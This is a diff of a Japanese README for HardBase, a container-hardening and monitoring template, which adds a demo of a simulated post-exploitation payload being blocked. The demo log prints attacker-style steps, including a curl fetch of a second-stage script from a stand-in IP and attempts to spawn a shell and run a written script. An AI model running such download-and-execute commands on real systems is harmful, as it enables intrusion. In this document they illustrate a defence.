@@ -1,16 +1,94 @@
-# HardBase
+<div align="center">
+
+<picture>
+  <source media="(prefers-color-scheme: dark)" srcset="docs/assets/hero-dark.png">
+  <img alt="HardBase — 攻撃者が使える道具が何も残っていないコンテナ" src="docs/assets/hero-light.png" width="860">
+</picture>
+
+<br>
+
+**最小構成で硬化済みの、セキュリティ監視を内蔵したコンテナイメージ。**
+nginx・PostgreSQL・Redis や自作アプリを、シェルもパッケージマネージャも、攻撃者が足がかりに
+できるものも持たないイメージとしてビルドし、すべてのコンテナを 1 つのエージェントで監視して
+SIEM へ送ります。
+
+[![images](https://github.com/sixbyte/HardBase/actions/workflows/images.yml/badge.svg)](https://github.com/sixbyte/HardBase/actions/workflows/images.yml)
+[![daily scan](https://github.com/sixbyte/HardBase/actions/workflows/scan.yml/badge.svg)](https://github.com/sixbyte/HardBase/actions/workflows/scan.yml)
+![hardening: build-enforced](https://img.shields.io/badge/%E7%A1%AC%E5%8C%96-%E3%83%93%E3%83%AB%E3%83%89%E6%99%82%E3%81%AB%E5%BC%B7%E5%88%B6-16a34a)
+![runtime: read-only · non-root · cap-drop ALL](https://img.shields.io/badge/%E5%AE%9F%E8%A1%8C%E6%99%82-read--only%20%C2%B7%20non--root%20%C2%B7%20cap--drop%20ALL-0ea5e9)
+![monitoring: syslog · SIEM](https://img.shields.io/badge/%E7%9B%A3%E8%A6%96-syslog%20%C2%B7%20SIEM-f97316)
 
 [English](README.md) · AI コーディングエージェント向け：[AGENTS.md](AGENTS.md)
 
-Docker / Kubernetes 向けに、**最小構成で硬化済みのコンテナイメージ**を作るためのテンプレートリポジトリです。検知ログとコンテナの起動停止ログを syslog や SIEM へ送る**セキュリティ監視**も組み込まれています。
+</div>
 
-- **最小OSイメージ**：`base-static`（約1MB）と `base-glibc`（約23MB）。シェル、パッケージマネージャ、coreutils を含まず、既定で非 root です。
-- **ビルド時の硬化チェック**：すべてのサービスイメージは `harden-check.sh` を通ります。シェル、パッケージマネージャ、setuid ファイル、誰でも書き込める場所、許可していない実行ファイルが含まれているとビルドが失敗します。
-- **実行時の硬化**：読み取り専用ルート、capabilities の全削除、`no-new-privileges`、リソース上限。
-- **サービスポリシー**：サービスごとの `policy.yaml` に、実行・書き込み・待ち受け・通信してよい範囲を書きます。許可外の実行ファイルがあればビルドが失敗し、Falco のルールとしてそれ以外の動作（突然外へ通信し始めた nginx など）を検知します。
-- **コマンド1つでセキュリティ状況を表示**：`make status` で全コンテナの硬化状況、許可プロセス、書き込み可能な場所、通信できる範囲、検知ルールを一覧できます。
-- **sentinel**：監視エージェントです。コンテナの起動停止、コンテナへの `exec`、硬化違反、（任意で）Falco によるカーネルレベルの検知を、stdout・syslog（RFC 5424）・SIEM の Webhook へ出力します。
-- **すぐ使えるサービス**：nginx、PostgreSQL、Redis、サンプル Web アプリ。`compose.yaml` のブロックのコメントを外すだけで有効になります。
+---
+
+## なぜ HardBase か
+
+コンテナの侵害は、最初のバグだけで終わらないことがほとんどです。攻撃者はコンテナに侵入した後、
+イメージに最初から入っている道具 — シェル、`curl`、パッケージマネージャ、書き込める
+ファイルシステム — を使って、次の段階をダウンロードし、横に広がり、居座ろうとします。
+**HardBase は、その道具を取り除き、試みを検知します。**
+
+- **足がかりになるものがない。** イメージは Debian パッケージを `scratch` にコピーして作ります。
+  シェル、パッケージマネージャ、`curl`/`wget`、coreutils を含まず、既定で非 root です。硬化済みの
+  `nginx` イメージに入る実行ファイルは **1 個**。公式 `nginx` イメージは **450 個**です。
+- **ビルド時に硬化を強制。** すべてのイメージは `harden-check.sh` を通ります。シェル、パッケージ
+  マネージャ、setuid ファイル、誰でも書き込める場所、`policy.yaml` に書いていない実行ファイルが
+  あればビルドが失敗します。
+- **実行時にも硬化を強制。** 読み取り専用ルート、capabilities の全削除、`no-new-privileges`、
+  `noexec` の tmpfs、リソース上限、データ層はインターネットに出られないネットワーク。
+- **サービスごとのポリシー。** 1 つの `policy.yaml` に、実行・書き込み・待ち受け・通信してよい
+  範囲を書きます。同じファイルが、想定外があればビルドを失敗させ、それ以外の動作を検知する Falco
+  ルールになります（突然外へ通信し始めた nginx、あってはならない書き込み、など）。
+- **監視エージェント 1 つ → あなたの SIEM へ。** `sentinel` が、コンテナの起動停止、コンテナへの
+  `exec`、硬化違反、（任意で）Falco によるカーネルレベルの検知を、stdout・syslog（RFC 5424）・
+  SIEM の Webhook へ出力します。
+- **状況をコマンド 1 つで確認。** `make status` で、全コンテナについて、どう硬化され、何が許可され、
+  何が検知されるかを表示します。
+
+| | 公式 `nginx:1.29` | `hardbase/nginx` |
+| --- | --- | --- |
+| イメージサイズ | 約 162 MB | **約 42 MB** |
+| 実行ファイル数 | 450 | **1**（`/usr/sbin/nginx`） |
+| setuid / setgid ファイル | 11 | **0** |
+| シェル / パッケージマネージャ | あり | **なし** |
+| 修正可能な HIGH/CRITICAL CVE（Trivy） | 多数 | **0** |
+| 実行時のルートファイルシステム | 書き込み可 | **読み取り専用** |
+
+<sub>本リポジトリで 2026-12-25 に計測（`docker create` + `docker export`、Trivy 0.77 を `--ignore-unfixed` で実行）。`make scan` と `make example-status` で再現できます。</sub>
+
+## 攻撃を止める様子を見る
+
+**HardBase で硬化したコンテナ**上で、わざと脆弱なサービスを動かし、バッファオーバーフロー RCE の
+後に攻撃者のペイロードが行うこと — `curl` で次の段階を取得し、`echo` でスクリプトを書いて実行する —
+を再現しました。すべての手順が硬化によって止められ、試みは監視側が検知します。
+
+<div align="center">
+<img alt="HardBase コンテナ内で RCE ペイロードが各段階で止められる様子" src="docs/assets/detection-proof.png" width="820">
+</div>
+
+```text
+[BLOCKED] exec curl http://203.0.113.7/x.sh -> exec: "curl": executable file not found in $PATH
+[BLOCKED] exec /bin/sh -c 'id'              -> fork/exec /bin/sh: no such file or directory
+[BLOCKED] write code to /app/x.sh           -> open /app/x.sh: read-only file system
+[BLOCKED] write code to /etc/x.sh           -> open /etc/x.sh: read-only file system
+[RAN]     write code to /tmp/x.sh           -> ok          # /tmp だけが書き込める…
+[BLOCKED] exec /tmp/x.sh                     -> fork/exec /tmp/x.sh: permission denied   # …が noexec
+```
+
+次の段階も、シェルも取れず、何も残らず、何も実行できません。さらに監視側がその動きを報告します。
+以下は、コンテナへの `exec` 試行に対する実際の `sentinel` イベントです。
+
+```json
+{"type":"detection.container_exec","severity":"high","source":"docker","rule":"exec-into-container",
+ "message":"Unexpected exec into a HardBase container: vuln-demo","process":{"cmdline":"/bin/sh "}}
+```
+
+詳しい手順、取得したすべてのログ、コンテナ内部の試みを捉える Falco ルール、そして実際に eBPF が
+使えるホストで何が必要かの正直な注記は、**[docs/detection-demo.ja.md](docs/detection-demo.ja.md)**
+にあります。
 
 ## クイックスタート
 
@@ -18,7 +96,8 @@ Docker / Kubernetes 向けに、**最小構成で硬化済みのコンテナイ�
 docker compose up -d
 ```
 
-最小OSイメージをビルドし、sentinel を起動します。アプリはまだ動きません。リポジトリのトップは OS レイヤーだけです。
+最小OSイメージをビルドし、`sentinel` を起動します。アプリはまだ動きません。リポジトリのトップは
+OS レイヤーだけです。
 
 フルスタック（nginx → Web アプリ → PostgreSQL / Redis）を試す場合：
 
@@ -28,6 +107,9 @@ docker compose up -d
 curl http://127.0.0.1:8080/        # nginx が配信する静的ページ
 curl http://127.0.0.1:8080/app/    # サンプル Web アプリへのプロキシ
 ```
+
+要件：Linux、Docker Engine 24+（Compose v2.24+）、`make`、`curl`。Falco（任意、カーネルレベルの
+検知に必要）には、eBPF/BTF 対応のカーネル（5.8+）と特権コンテナを起動できる権限も必要です。
 
 ## 仕組み
 
@@ -99,6 +181,7 @@ sequenceDiagram
 | `templates/` | 独自サービス用の Dockerfile ひな形 |
 | `examples/full-stack/` | 全サービスを有効にした構成と、ログ出力テスト |
 | `policies/` | ポリシーの書式とサンプル、HardBase 用の Falco ルール。seccomp とワークロードプロファイル（予定） |
+| `docs/` | 検知の実証とその取得ログ |
 | `.github/workflows/` | CI、週次の再ビルド、毎日の脆弱性スキャン |
 
 ## nginx・PostgreSQL・Redis を追加する
@@ -108,9 +191,9 @@ sequenceDiagram
 | サービス | コメントを外すもの | イメージサイズ |
 | --- | --- | --- |
 | nginx | `nginx`、ネットワーク `frontend` | 約42MB |
-| サンプル Web アプリ | `web`、ネットワーク `frontend` と `backend` | 約22MB |
-| PostgreSQL 17 | `db`、`db-init`、`secrets-init`、ネットワーク `backend`、ボリューム `db-data`・`db-secrets`・`redis-secrets` | 約130MB（公式イメージは約670MB） |
-| Redis 8 | `redis`、`secrets-init`、ネットワーク `backend`、ボリューム `redis-data`・`redis-secrets`・`db-secrets` | 約79MB |
+| サンプル Web アプリ | `web`、ネットワーク `frontend` と `backend` | 約23MB |
+| PostgreSQL 17 | `db`、`db-init`、`secrets-init`、ネットワーク `backend`、ボリューム `db-data`・`db-secrets`・`redis-secrets` | 約113MB（公式イメージは約670MB） |
+| Redis 8 | `redis`、`secrets-init`、ネットワーク `backend`、ボリューム `redis-data`・`redis-secrets`・`db-secrets` | 約63MB |
 
 そのあと、もう一度 `docker compose up -d` を実行します。PostgreSQL と Redis のパスワードは初回起動時に生成され、サービスごとのボリュームに保存されます。distroless の DB イメージにはシェルがないため、`initdb` は公式イメージで動く一時コンテナ `db-init` で1回だけ実行されます。常駐するのは硬化済みのイメージだけです。
 
